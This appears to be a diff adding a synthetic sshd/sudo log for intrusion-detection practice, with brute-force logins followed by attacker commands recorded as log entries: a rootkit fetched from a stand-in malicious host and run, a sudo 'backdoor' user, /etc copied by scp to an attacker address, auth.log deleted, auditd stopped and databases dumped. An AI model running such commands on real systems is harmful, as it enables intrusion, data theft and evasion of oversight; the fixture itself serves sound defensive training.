@@ -1,0 +1,80 @@
+Apr  3 08:00:00 web-server sshd[12345]: Accepted publickey for admin from 192.168.1.50 port 54321 ssh2: RSA SHA256:abc123
+Apr  3 08:00:05 web-server sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/ls /var/log
+Apr  3 08:00:10 web-server sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/cat /etc/passwd
+Apr  3 08:05:15 db-server sshd[12346]: Failed password for root from 45.33.22.11 port 55001 ssh2
+Apr  3 08:05:18 db-server sshd[12347]: Failed password for root from 45.33.22.11 port 55002 ssh2
+Apr  3 08:05:21 db-server sshd[12348]: Failed password for root from 45.33.22.11 port 55003 ssh2
+Apr  3 08:05:24 db-server sshd[12349]: Failed password for root from 45.33.22.11 port 55004 ssh2
+Apr  3 08:05:27 db-server sshd[12350]: Failed password for root from 45.33.22.11 port 55005 ssh2
+Apr  3 08:05:30 db-server sshd[12351]: Failed password for admin from 45.33.22.11 port 55006 ssh2
+Apr  3 08:05:33 db-server sshd[12352]: Failed password for admin from 45.33.22.11 port 55007 ssh2
+Apr  3 08:05:36 db-server sshd[12353]: Failed password for admin from 45.33.22.11 port 55008 ssh2
+Apr  3 08:05:39 db-server sshd[12354]: Failed password for admin from 45.33.22.11 port 55009 ssh2
+Apr  3 08:05:42 db-server sshd[12355]: Failed password for admin from 45.33.22.11 port 55010 ssh2
+Apr  3 08:05:45 db-server sshd[12356]: Accepted password for admin from 45.33.22.11 port 55011 ssh2
+Apr  3 08:06:00 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/whoami
+Apr  3 08:06:05 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/id
+Apr  3 08:06:10 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Apr  3 08:06:15 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/sbin/useradd -m backdoor
+Apr  3 08:06:20 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/passwd backdoor
+Apr  3 08:06:25 db-server sudo: admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo backdoor
+Apr  3 08:10:30 app-server sshd[12357]: Failed password for user1 from 185.199.110.153 port 56001 ssh2
+Apr  3 08:10:33 app-server sshd[12358]: Failed password for user1 from 185.199.110.153 port 56002 ssh2
+Apr  3 08:10:36 app-server sshd[12359]: Failed password for user1 from 185.199.110.153 port 56003 ssh2
+Apr  3 08:10:39 app-server sshd[12360]: Failed password for user2 from 185.199.110.153 port 56004 ssh2
+Apr  3 08:10:42 app-server sshd[12361]: Failed password for user2 from 185.199.110.153 port 56005 ssh2
+Apr  3 08:10:45 app-server sshd[12362]: Failed password for user2 from 185.199.110.153 port 56006 ssh2
+Apr  3 08:10:48 app-server sshd[12363]: Failed password for developer from 185.199.110.153 port 56007 ssh2
+Apr  3 08:10:51 app-server sshd[12364]: Failed password for developer from 185.199.110.153 port 56008 ssh2
+Apr  3 08:10:54 app-server sshd[12365]: Failed password for developer from 185.199.110.153 port 56009 ssh2
+Apr  3 08:15:00 mail-server sshd[12366]: Accepted publickey for postmaster from 192.168.1.100 port 57001 ssh2: RSA SHA256:def456
+Apr  3 08:15:05 mail-server sudo: postmaster : TTY=pts/0 ; PWD=/home/postmaster ; USER=root ; COMMAND=/usr/bin/systemctl status postfix
+Apr  3 08:15:10 mail-server sudo: postmaster : TTY=pts/0 ; PWD=/home/postmaster ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/mail.log
+Apr  3 08:20:15 backup-server sshd[12367]: Failed password for backup from 203.0.113.50 port 58001 ssh2
+Apr  3 08:20:18 backup-server sshd[12368]: Failed password for backup from 203.0.113.50 port 58002 ssh2
+Apr  3 08:20:21 backup-server sshd[12369]: Failed password for backup from 203.0.113.50 port 58003 ssh2
+Apr  3 08:20:24 backup-server sshd[12370]: Failed password for backup from 203.0.113.50 port 58004 ssh2
+Apr  3 08:20:27 backup-server sshd[12371]: Failed password for backup from 203.0.113.50 port 58005 ssh2
+Apr  3 08:20:30 backup-server sshd[12372]: Accepted password for backup from 203.0.113.50 port 58006 ssh2
+Apr  3 08:20:45 backup-server sudo: backup : TTY=pts/2 ; PWD=/home/backup ; USER=root ; COMMAND=/bin/tar czf /tmp/backup.tar.gz /etc
+Apr  3 08:20:50 backup-server sudo: backup : TTY=pts/2 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/scp /tmp/backup.tar.gz attacker@203.0.113.50:/tmp/
+Apr  3 08:25:00 web-server sshd[12373]: Failed password for www-data from 198.51.100.88 port 59001 ssh2
+Apr  3 08:25:03 web-server sshd[12374]: Failed password for www-data from 198.51.100.88 port 59002 ssh2
+Apr  3 08:25:06 web-server sshd[12375]: Failed password for www-data from 198.51.100.88 port 59003 ssh2
+Apr  3 08:25:09 web-server sshd[12376]: Failed password for nginx from 198.51.100.88 port 59004 ssh2
+Apr  3 08:25:12 web-server sshd[12377]: Failed password for nginx from 198.51.100.88 port 59005 ssh2
+Apr  3 08:25:15 web-server sshd[12378]: Failed password for nginx from 198.51.100.88 port 59006 ssh2
+Apr  3 08:30:20 db-server sudo: admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget http://malicious-site.com/rootkit.sh
+Apr  3 08:30:25 db-server sudo: admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/chmod +x rootkit.sh
+Apr  3 08:30:30 db-server sudo: admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash rootkit.sh
+Apr  3 08:30:35 db-server sudo: admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/rm -rf /var/log/auth.log
+Apr  3 08:30:40 db-server sudo: admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd
+Apr  3 08:35:45 app-server sshd[12379]: Accepted publickey for jenkins from 192.168.1.200 port 60001 ssh2: RSA SHA256:ghi789
+Apr  3 08:35:50 app-server sudo: jenkins : TTY=pts/3 ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/usr/bin/docker ps
+Apr  3 08:35:55 app-server sudo: jenkins : TTY=pts/3 ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/usr/bin/docker exec -it webapp /bin/bash
+Apr  3 08:40:00 monitoring-server sshd[12380]: Failed password for nagios from 45.67.89.12 port 61001 ssh2
+Apr  3 08:40:03 monitoring-server sshd[12381]: Failed password for nagios from 45.67.89.12 port 61002 ssh2
+Apr  3 08:40:06 monitoring-server sshd[12382]: Failed password for nagios from 45.67.89.12 port 61003 ssh2
+Apr  3 08:40:09 monitoring-server sshd[12383]: Failed password for zabbix from 45.67.89.12 port 61004 ssh2
+Apr  3 08:40:12 monitoring-server sshd[12384]: Failed password for zabbix from 45.67.89.12 port 61005 ssh2
+Apr  3 08:40:15 monitoring-server sshd[12385]: Failed password for zabbix from 45.67.89.12 port 61006 ssh2
+Apr  3 08:45:20 db-server sudo: backdoor : TTY=pts/4 ; PWD=/home/backdoor ; USER=root ; COMMAND=/bin/netstat -tulpn
+Apr  3 08:45:25 db-server sudo: backdoor : TTY=pts/4 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/ps aux
+Apr  3 08:45:30 db-server sudo: backdoor : TTY=pts/4 ; PWD=/home/backdoor ; USER=root ; COMMAND=/bin/cat /etc/mysql/my.cnf
+Apr  3 08:45:35 db-server sudo: backdoor : TTY=pts/4 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/mysql -u root -p
+Apr  3 08:45:40 db-server sudo: backdoor : TTY=pts/4 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/mysqldump -u root -p --all-databases > /tmp/db_dump.sql
+Apr  3 08:50:45 web-server sshd[12386]: Failed password for root from 10.0.0.100 port 62001 ssh2
+Apr  3 08:50:48 web-server sshd[12387]: Failed password for root from 10.0.0.100 port 62002 ssh2
+Apr  3 08:50:51 web-server sshd[12388]: Failed password for root from 10.0.0.100 port 62003 ssh2
+Apr  3 08:50:54 web-server sshd[12389]: Failed password for root from 10.0.0.100 port 62004 ssh2
+Apr  3 08:50:57 web-server sshd[12390]: Failed password for root from 10.0.0.100 port 62005 ssh2
+Apr  3 08:55:00 app-server sudo: jenkins : TTY=pts/3 ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/usr/bin/apt-get update
+Apr  3 08:55:05 app-server sudo: jenkins : TTY=pts/3 ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/usr/bin/apt-get install -y nmap
+Apr  3 08:55:10 app-server sudo: jenkins : TTY=pts/3 ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/usr/bin/nmap -sS 192.168.1.0/24
+Apr  3 09:00:15 db-server sshd[12391]: Connection closed by 45.33.22.11 port 55011 [preauth]
+Apr  3 09:00:20 backup-server sshd[12392]: Connection closed by 203.0.113.50 port 58006 [preauth]
+Apr  3 09:05:25 mail-server sudo: postmaster : TTY=pts/0 ; PWD=/home/postmaster ; USER=root ; COMMAND=/usr/bin/systemctl restart postfix
+Apr  3 09:10:30 web-server sshd[12393]: Accepted publickey for admin from 192.168.1.50 port 63001 ssh2: RSA SHA256:abc123
+Apr  3 09:10:35 web-server sudo: admin : TTY=pts/5 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/last -n 50
+Apr  3 09:10:40 web-server sudo: admin : TTY=pts/5 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/w
+Apr  3 09:10:45 web-server sudo: admin : TTY=pts/5 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/grep "Failed password" /var/log/auth.log
